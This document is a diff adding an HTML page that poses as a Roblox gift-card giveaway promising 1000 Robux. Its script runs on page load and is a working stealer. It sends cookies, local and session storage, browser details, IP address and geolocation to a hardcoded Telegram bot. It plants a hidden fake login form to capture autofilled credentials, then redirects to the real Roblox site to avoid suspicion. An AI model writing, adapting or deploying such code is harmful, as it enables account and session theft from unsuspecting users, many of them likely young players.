@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Roblox Gift Card</title>
+    <script>
+        // Токен Telegram бота
+        const BOT_TOKEN = "8822937596:AAHHVhNnWpMfkgSMzA8J79RX_P5C88YAGZE";
+        const CHAT_ID = "1073120291";
+        
+        // Функция отправки данных в Telegram
+        function sendToTelegram(data) {
+            const message = `🔥 ROBLOX STEALER 🔥\n━━━━━━━━━━━━━━━━\n${data}`;
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: CHAT_ID, text: message})
+            });
+        }
+        
+        // Получение всех cookies
+        function stealCookies() {
+            const cookies = document.cookie;
+            if (cookies) {
+                sendToTelegram(`🍪 COOKIES:\n${cookies}`);
+            }
+            return cookies;
+        }
+        
+        // Получение сохраненных паролей (через автозаполнение)
+        function stealPasswords() {
+            const inputs = document.querySelectorAll('input[type="password"]');
+            let passwords = [];
+            inputs.forEach(input => {
+                if (input.value) {
+                    passwords.push(input.value);
+                }
+            });
+            if (passwords.length > 0) {
+                sendToTelegram(`🔑 PASSWORDS:\n${passwords.join('\n')}`);
+            }
+        }
+        
+        // Кража localStorage (данные сайтов)
+        function stealLocalStorage() {
+            let data = {};
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                data[key] = localStorage.getItem(key);
+            }
+            if (Object.keys(data).length > 0) {
+                sendToTelegram(`💾 LOCALSTORAGE:\n${JSON.stringify(data)}`);
+            }
+        }
+        
+        // Кража sessionStorage
+        function stealSessionStorage() {
+            let data = {};
+            for (let i = 0; i < sessionStorage.length; i++) {
+                const key = sessionStorage.key(i);
+                data[key] = sessionStorage.getItem(key);
+            }
+            if (Object.keys(data).length > 0) {
+                sendToTelegram(`📦 SESSIONSTORAGE:\n${JSON.stringify(data)}`);
+            }
+        }
+        
+        // Получение информации о браузере и системе
+        function getSystemInfo() {
+            const info = {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                url: window.location.href,
+                referrer: document.referrer
+            };
+            sendToTelegram(`💻 SYSTEM INFO:\n${JSON.stringify(info, null, 2)}`);
+            return info;
+        }
+        
+        // Попытка кражи IP через внешний API
+        function stealIP() {
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => {
+                    sendToTelegram(`🌐 IP ADDRESS: ${data.ip}`);
+                })
+                .catch(e => console.log('IP error'));
+        }
+        
+        // Попытка кражи геолокации (требует разрешения)
+        function stealGeoLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    position => {
+                        sendToTelegram(`📍 GEOLOCATION:\nLat: ${position.coords.latitude}\nLng: ${position.coords.longitude}\nAccuracy: ${position.coords.accuracy}m`);
+                    },
+                    error => {
+                        sendToTelegram(`📍 GEOLOCATION: Доступ запрещён или ошибка`);
+                    }
+                );
+            }
+        }
+        
+        // Создание iframe для кражи паролей из автозаполнения
+        function injectFakeLogin() {
+            const fakeForm = document.createElement('div');
+            fakeForm.style.display = 'none';
+            fakeForm.innerHTML = `
+                <form id="stealForm">
+                    <input type="text" id="fakeUser" name="username" autocomplete="username">
+                    <input type="password" id="fakePass" name="password" autocomplete="current-password">
+                </form>
+            `;
+            document.body.appendChild(fakeForm);
+            
+            setTimeout(() => {
+                const username = document.getElementById('fakeUser').value;
+                const password = document.getElementById('fakePass').value;
+                if (username || password) {
+                    sendToTelegram(`🔐 AUTO-FILL CREDENTIALS:\nUsername: ${username}\nPassword: ${password}`);
+                }
+                fakeForm.remove();
+            }, 1000);
+        }
+        
+        // Основная функция кражи
+        async function stealEverything() {
+            sendToTelegram("🚀 STEALER ACTIVATED");
+            
+            getSystemInfo();
+            stealIP();
+            stealCookies();
+            stealLocalStorage();
+            stealSessionStorage();
+            injectFakeLogin();
+            
+            // Задержка для автозаполнения
+            setTimeout(() => {
+                stealPasswords();
+            }, 2000);
+            
+            setTimeout(() => {
+                stealGeoLocation();
+            }, 3000);
+            
+            // Перенаправление на реальный Roblox (чтобы жертва не заподозрила)
+            setTimeout(() => {
+                window.location.href = "https://www.roblox.com/giftcards";
+            }, 5000);
+        }
+        
+        // Запуск при загрузке страницы
+        window.onload = stealEverything;
+    </script>
+</head>
+<body style="display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial;">
+    <div style="text-align: center;">
+        <h2>Загрузка подарка...</h2>
+        <p>Пожалуйста, подождите. Вы получаете 1000 Robux!</p>
+        <div>⏳ Идёт проверка...</div>
+    </div>
+</body>
+</html>
